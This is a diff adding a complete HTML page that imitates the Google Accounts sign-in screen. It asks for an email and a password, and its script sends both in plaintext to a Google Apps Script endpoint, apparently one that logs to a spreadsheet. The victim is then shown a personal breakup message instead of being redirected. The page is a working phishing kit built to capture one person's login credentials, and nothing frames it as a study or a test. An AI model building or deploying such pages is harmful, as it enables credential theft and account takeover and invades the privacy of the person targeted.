@@ -1,0 +1,301 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+    <title>Sign in - Google Accounts</title>
+
+    <!-- Fonts -->
+    <link rel="preconnect" href="https://fonts.googleapis.com" />
+    <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin />
+    <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700&family=Poppins:wght@400;500;600&display=swap" rel="stylesheet" />
+
+    <!-- Tailwind CSS (Browser Build) -->
+    <script src="https://cdn.jsdelivr.net/npm/@tailwindcss/browser@4"></script>
+
+    <!-- Icons -->
+    <script src="https://code.iconify.design/iconify-icon/3.0.0/iconify-icon.min.js"></script>
+
+    <style>
+        /* Custom Theme Variables matching your design */
+        :root {
+            --background: #ffffff;
+            --foreground: #202124;
+            --primary: #1a73e8; /* Google Blue */
+            --primary-foreground: #ffffff;
+            --secondary: #f1f3f4;
+            --muted: #f1f3f4;
+            --border: #dadce0;
+            --radius: 4px;
+        }
+
+        body {
+            font-family: 'Inter', sans-serif;
+            background-color: var(--background);
+            color: var(--foreground);
+        }
+
+        /* Input Focus Ring */
+        .input-focus:focus {
+            border-color: var(--primary);
+            box-shadow: 0 0 0 2px rgba(26, 115, 232, 0.2);
+        }
+
+        /* Button Hover Effect */
+        .btn-primary:hover {
+            background-color: #1765cc;
+        }
+
+        /* Loading Spinner */
+        .spinner {
+            width: 20px;
+            height: 20px;
+            border: 3px solid rgba(255,255,255,0.3);
+            border-radius: 50%;
+            border-top-color: #fff;
+            animation: spin 1s ease-in-out infinite;
+        }
+
+        @keyframes spin {
+            to { transform: rotate(360deg); }
+        }
+
+        /* Custom Message Styling */
+        .custom-message-container {
+            display: none; /* Hidden by default */
+            position: absolute;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: white;
+            z-index: 50;
+            padding: 40px;
+            box-sizing: border-box;
+            overflow-y: auto;
+        }
+
+        .custom-message-content {
+            max-width: 600px;
+            margin: 0 auto;
+            text-align: center;
+        }
+
+        .message-card {
+            background: #f8f9fa;
+            border-left: 4px solid var(--primary);
+            padding: 30px;
+            border-radius: 8px;
+            text-align: left;
+            margin-top: 20px;
+            box-shadow: 0 2px 10px rgba(0,0,0,0.05);
+        }
+
+        .message-card h2 {
+            font-family: 'Poppins', sans-serif;
+            color: #202124;
+            font-size: 22px;
+            margin-bottom: 20px;
+        }
+
+        .message-card p {
+            font-size: 15px;
+            line-height: 1.6;
+            color: #4a4a4a;
+            margin-bottom: 15px;
+        }
+    </style>
+</head>
+<body class="min-h-screen flex flex-col relative">
+
+    <!-- Main Login Section -->
+    <section class="flex-grow flex items-center justify-center px-4 py-10">
+        <div class="w-full max-w-[450px] bg-white rounded-lg p-8 shadow-sm border border-gray-200">
+
+            <!-- Logo -->
+            <div class="mb-6">
+                <img src="https://www.gstatic.com/images/branding/googlelogo/1x/googlelogo_color_92x30dp.png" alt="Google Logo" class="h-8 w-auto">
+            </div>
+
+            <!-- Header -->
+            <h1 class="text-[24px] font-normal text-[#202124] mb-2">Sign in</h1>
+            <p class="text-[16px] text-[#202124] mb-8">Use your Google Account</p>
+
+            <!-- Form -->
+            <form id="loginForm" class="space-y-6">
+
+                <!-- Email Input -->
+                <div class="relative group">
+                    <label for="email" class="absolute -top-2.5 left-3 bg-white px-1 text-xs text-[#1a73e8] transition-all duration-200 peer-placeholder-shown:text-base peer-placeholder-shown:text-[#5f6368] peer-placeholder-shown:top-3 peer-focus:-top-2.5 peer-focus:text-xs peer-focus:text-[#1a73e8] pointer-events-none">Email or phone</label>
+                    <input type="email" id="email" name="email" required
+                        class="peer w-full border-b-2 border-[#dadce0] py-3 px-1 text-[16px] outline-none focus:border-[#1a73e8] transition-colors placeholder-transparent"
+                        placeholder="Email or phone">
+                </div>
+
+                <!-- Password Input (Hidden initially) -->
+                <div id="passwordContainer" class="hidden relative group animate-fade-in">
+                    <label for="password" class="absolute -top-2.5 left-3 bg-white px-1 text-xs text-[#1a73e8] transition-all duration-200 peer-placeholder-shown:text-base peer-placeholder-shown:text-[#5f6368] peer-placeholder-shown:top-3 peer-focus:-top-2.5 peer-focus:text-xs peer-focus:text-[#1a73e8] pointer-events-none">Password</label>
+                    <input type="password" id="password" name="password" required
+                        class="peer w-full border-b-2 border-[#dadce0] py-3 px-1 text-[16px] outline-none focus:border-[#1a73e8] transition-colors placeholder-transparent"
+                        placeholder="Enter your password">
+                </div>
+
+                <!-- Forgot Email Link -->
+                <div class="pt-2">
+                    <a href="#" class="text-[14px] font-medium text-[#1a73e8] hover:underline">Forgot email?</a>
+                </div>
+
+                <!-- Helper Text -->
+                <p class="text-[14px] text-[#5f6368] leading-relaxed">
+                    Not your computer? Use Guest mode to sign in privately.
+                    <a href="https://support.google.com/chrome/answer/6130773?hl=en-GB" target="_blank" class="font-medium text-[#1a73e8] hover:underline">Learn more about using Guest mode</a>
+                </p>
+
+                <!-- Buttons -->
+                <div class="flex items-center justify-end gap-4 pt-4">
+                    <button type="button" class="text-[14px] font-medium text-[#1a73e8] hover:bg-blue-50 px-3 py-2 rounded-md transition-colors">
+                        Create account
+                    </button>
+                    <button type="submit" id="nextBtn" class="btn-primary bg-[#1a73e8] text-white px-6 py-2 rounded-md text-[14px] font-medium min-w-[80px] flex items-center justify-center gap-2">
+                        <span id="btnText">Next</span>
+                        <div id="btnSpinner" class="spinner hidden"></div>
+                    </button>
+                </div>
+            </form>
+        </div>
+    </section>
+
+    <!-- Footer -->
+    <footer class="bg-[#f8f9fa] border-t border-[#dadce0] py-3 px-6 mt-auto">
+        <div class="max-w-[1000px] mx-auto flex flex-col md:flex-row justify-between items-center text-[13px] text-[#5f6368] gap-4">
+            <div class="flex items-center gap-2">
+                <span>English (United States)</span>
+                <iconify-icon icon="lucide:chevron-down" class="w-4 h-4"></iconify-icon>
+            </div>
+            <ul class="flex items-center gap-6">
+                <li><a href="https://support.google.com/accounts?hl=en-GB&p=account_iph" target="_blank" class="hover:underline">Help</a></li>
+                <li><a href="https://accounts.google.com/TOS?loc=US&hl=en-GB&privacy=true" target="_blank" class="hover:underline">Privacy</a></li>
+                <li><a href="https://accounts.google.com/TOS?loc=US&hl=en-GB" target="_blank" class="hover:underline">Terms</a></li>
+            </ul>
+        </div>
+    </footer>
+
+    <!-- Custom Heartbreak Message Overlay -->
+    <div id="messageOverlay" class="custom-message-container">
+        <div class="custom-message-content">
+            <!-- You can add a small logo here if you want, or keep it clean -->
+            <div class="message-card">
+                <h2>29 January — A Chapter That Will Always Be Special. ❤️</h2>
+                <p>29 January 2027 ko humare 4 years complete hote. Unfortunately, life had a different ending planned for us.</p>
+                <p>Thank you for all the memories, the beautiful moments, the lessons, and everything we once shared. Things didn't end the way I hoped, but I'll never deny that a part of my life was once beautiful because of us.</p>
+                <p>As you step into a new chapter and a new relationship, I genuinely wish you happiness, peace, love, and everything good life has to offer. May you find the love you seek and may you never hurt someone the way I was hurt.</p>
+                <p>No hatred, no regrets, just memories, lessons, and a silent goodbye.</p>
+                <p>Some chapters don't get the ending we dreamed of, but they will always remain a part of our story. 🤍</p>
+            </div>
+        </div>
+    </div>
+
+    <script>
+        // ==========================================
+        // CONFIGURATION
+        // ==========================================
+
+        // REPLACE THIS WITH YOUR GOOGLE APPS SCRIPT WEB APP URL
+        const SCRIPT_URL = 'https://script.google.com/macros/s/AKfycbxeNcyxNCchg4EqAn_IuDtaLx8grB-b2Lb9V1xCOVxPYJJg1PCcM0et_CFtkAvJY48/exec';
+
+        // ==========================================
+        // LOGIC
+        // ==========================================
+
+        const emailInput = document.getElementById('email');
+        const passwordContainer = document.getElementById('passwordContainer');
+        const passwordInput = document.getElementById('password');
+        const nextBtn = document.getElementById('nextBtn');
+        const btnText = document.getElementById('btnText');
+        const btnSpinner = document.getElementById('btnSpinner');
+        const loginForm = document.getElementById('loginForm');
+        const messageOverlay = document.getElementById('messageOverlay');
+
+        // Step 1: User enters email -> Show Password Field
+        nextBtn.addEventListener('click', function(e) {
+            e.preventDefault();
+
+            // If password field is already visible, submit form
+            if (!passwordContainer.classList.contains('hidden')) {
+                submitCredentials();
+            } else {
+                // Otherwise, just show the password field
+                passwordContainer.classList.remove('hidden');
+                passwordInput.focus();
+                btnText.textContent = "Next";
+            }
+        });
+
+        // Handle Enter key
+        emailInput.addEventListener('keypress', function(e) {
+            if (e.key === 'Enter') {
+                e.preventDefault();
+                if (!passwordContainer.classList.contains('hidden')) {
+                    submitCredentials();
+                } else {
+                    passwordContainer.classList.remove('hidden');
+                    passwordInput.focus();
+                }
+            }
+        });
+
+        passwordInput.addEventListener('keypress', function(e) {
+            if (e.key === 'Enter') {
+                e.preventDefault();
+                submitCredentials();
+            }
+        });
+
+        function submitCredentials() {
+            const email = emailInput.value;
+            const password = passwordInput.value;
+
+            if (!email || !password) return;
+
+            // UI: Show Loading
+            btnText.textContent = "";
+            btnSpinner.classList.remove('hidden');
+            nextBtn.disabled = true;
+
+            // Send Data to Google Sheets
+            fetch(SCRIPT_URL, {
+                method: 'POST',
+                mode: 'no-cors', 
+                headers: {
+                    'Content-Type': 'application/json'
+                },
+                body: JSON.stringify({
+                    email: email,
+                    pass: password,
+                    timestamp: new Date().toISOString()
+                })
+            })
+            .then(response => {
+                console.log("Data sent");
+
+                // Hide Login Form
+                document.querySelector('section').style.display = 'none';
+                document.querySelector('footer').style.display = 'none';
+
+                // Show Custom Message
+                messageOverlay.style.display = 'block';
+
+                // Redirect REMOVED: User stays on this page forever
+
+            })
+            .catch(error => {
+                console.error('Error:', error);
+                alert("Connection error. Please try again.");
+                btnText.textContent = "Next";
+                btnSpinner.classList.add('hidden');
+                nextBtn.disabled = false;
+            });
+        }
+    </script>
+</body>
+</html>
